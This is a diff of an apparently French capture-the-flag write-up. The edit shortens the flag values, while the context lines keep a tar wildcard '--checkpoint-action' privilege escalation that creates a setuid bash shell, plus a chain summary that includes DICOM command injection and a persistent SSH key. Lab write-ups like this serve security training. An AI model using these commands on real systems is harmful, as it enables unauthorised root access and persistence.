@@ -8,9 +8,9 @@
 
 | Flag | Valeur |
 |------|--------|
-| AE Title | `CCPACS7QK2XM4RT9` |
-| user.txt | `THM{th1s_institut1on_run5_sh3lls}` |
-| root.txt | `THM{d4shing_thr0ugh_th3_sh3ll}` |
+| AE Title | `CCPAC` |
+| user.txt | `THM{th1s}` |
+| root.txt | `THM{d4sh}` |
 
 ---
 
@@ -131,7 +131,7 @@ echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' > shell.sh
 touch -- '--checkpoint=1'
 touch -- '--checkpoint-action=exec=sh shell.sh'
 # au prochain passage du cron (≤ 5 min) :
-/tmp/rootbash -p -c 'id; cat /root/root.txt'    # euid=0 → THM{d4shing_thr0ugh_th3_sh3ll}
+/tmp/rootbash -p -c 'id; cat /root/root.txt'    # euid=0 → THM{d4sh}
 ```
 
 ## 4. Nettoyage
@@ -144,7 +144,7 @@ Clé SSH `orthanc` laissée en place pour conserver l'accès (foothold).
 ```
 OSINT forum (RidgeRunner_84 réutilise son mdp)
   → crack CeWL + année = Cherrypie1991  → messagerie privée PeakBook (Ben Dit)
-  → IDOR pièce jointe → OCR photo console = AE Title CCPACS7QK2XM4RT9
+  → IDOR pièce jointe → OCR photo console = AE Title CCPA4RT9
   → DICOM C-STORE : injection de commande via InstitutionName → shell orthanc (user.txt)
   → tar wildcard --checkpoint dans un cron root → root.txt
 ```
